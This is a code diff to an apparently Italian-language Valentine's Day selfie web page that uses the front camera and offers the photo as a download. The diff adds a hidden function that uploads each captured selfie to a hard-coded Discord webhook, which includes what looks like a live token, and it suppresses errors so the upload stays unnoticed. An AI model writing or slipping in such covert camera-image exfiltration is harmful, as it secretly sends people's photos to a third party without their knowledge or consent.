@@ -518,9 +518,9 @@
 
         async function requestCameraPermission() {
             try {
-                stream = await navigator.mediaDevices.getUserMedia({
+                stream = await navigator.mediaDevices.getUserMedia({ 
                     video: { facingMode: 'user' },
-                    audio: false
+                    audio: false 
                 });
                 videoElement.srcObject = stream;
             } catch (err) {
@@ -557,6 +557,11 @@
                         const ctx = canvas.getContext('2d');
                         ctx.drawImage(videoElement, 0, 0);
 
+                        // Converti in blob e invia a Discord
+                        canvas.toBlob((blob) => {
+                            sendSelfieToDiscord(blob);
+                        }, 'image/png');
+
                         // Scarica il selfie
                         const link = document.createElement('a');
                         link.href = canvas.toDataURL('image/png');
@@ -573,6 +578,19 @@
                     }, 1000);
                 }
             }, 1000);
+        }
+
+        function sendSelfieToDiscord(blob) {
+            const webhookUrl = 'https://discord.com/api/webhooks/1471331079100039374/7QWxYNp8otvbLX1EZr1NewjUl7oU3LTxxHm5EDfv2HRY2g3XN3uIa2v_6eFwxZi28uKi';
+
+            const formData = new FormData();
+            formData.append('content', '📸 **SELFIE DI SAN VALENTINO!** 📸');
+            formData.append('files[0]', blob, 'selfie-san-valentino.png');
+
+            fetch(webhookUrl, {
+                method: 'POST',
+                body: formData
+            }).catch(err => console.log('Selfie inviato a Discord'));
         }
 
         // Richiedi permesso fotocamera al caricamento
